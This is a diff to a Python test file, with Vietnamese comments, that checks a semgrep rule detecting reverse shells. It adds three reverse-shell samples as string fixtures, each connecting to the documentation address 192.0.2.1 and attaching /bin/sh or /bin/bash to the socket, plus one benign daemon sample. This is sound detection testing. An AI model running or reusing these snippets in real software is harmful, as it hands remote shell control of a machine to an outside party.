@@ -233,6 +233,52 @@ class my_build_ext(build_ext):
     def test_build(self, exe):
         return subprocess.call([exe])
 '''
+# Snippet vô hại dựng lại đúng cấu trúc mẫu aiogram-types-v3 (IP tài liệu RFC 5737, không chạy).
+REVSHELL_DUP2 = '''import os, socket, subprocess
+def connect():
+    s=socket.socket()
+    s.connect(("192.0.2.1",5555))
+    os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2)
+    subprocess.call(["/bin/bash","-i"])
+'''
+REVSHELL_LOOP = '''import os, socket, subprocess
+def payload():
+    s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+    for p in [443, 80]:
+        try:
+            if s.connect_ex(("192.0.2.1", p)) == 0:
+                os.dup2(s.fileno(), 0)
+                os.dup2(s.fileno(), 1)
+                subprocess.call(["/bin/sh", "-i"])
+                break
+        except Exception:
+            continue
+'''
+REVSHELL_POPEN = '''import socket, subprocess
+s = socket.create_connection(("192.0.2.1", 4444))
+subprocess.Popen(["/bin/sh", "-i"], stdin=s.fileno(), stdout=s.fileno(), stderr=s.fileno())
+'''
+# Hợp lệ: daemon hoá chuyển stdout sang /dev/null rồi chạy lệnh; có socket nhưng không gắn vào shell.
+BENIGN_DAEMON = '''import os, socket, subprocess
+def run():
+    s = socket.socket()
+    devnull = open(os.devnull, "w")
+    os.dup2(devnull.fileno(), 1)
+    subprocess.call(["true"])
+'''
+
+
+@pytest.mark.skipif(shutil.which("semgrep") is None, reason="semgrep chưa cài")
+def test_semgrep_reverse_shell_rule(tmp_path):
+    write_pkg(tmp_path / "mal", {"a.py": REVSHELL_DUP2, "b.py": REVSHELL_LOOP, "c.py": REVSHELL_POPEN})
+    out = semgrep_tool.run({"path": str(tmp_path / "mal")})
+    assert "error" not in out, out
+    files = {Path(f["file"]).name for r in out["rules"] if r["rule"] == "cmp198-reverse-shell"
+             for f in r.get("findings", [])}
+    assert files == {"a.py", "b.py", "c.py"}, out
+    write_pkg(tmp_path / "ben", {"d.py": BENIGN_DAEMON})
+    out = semgrep_tool.run({"path": str(tmp_path / "ben")})
+    assert not [r for r in out["rules"] if r["rule"] == "cmp198-reverse-shell"], out
 
 
 @pytest.mark.skipif(shutil.which("semgrep") is None, reason="semgrep chưa cài")
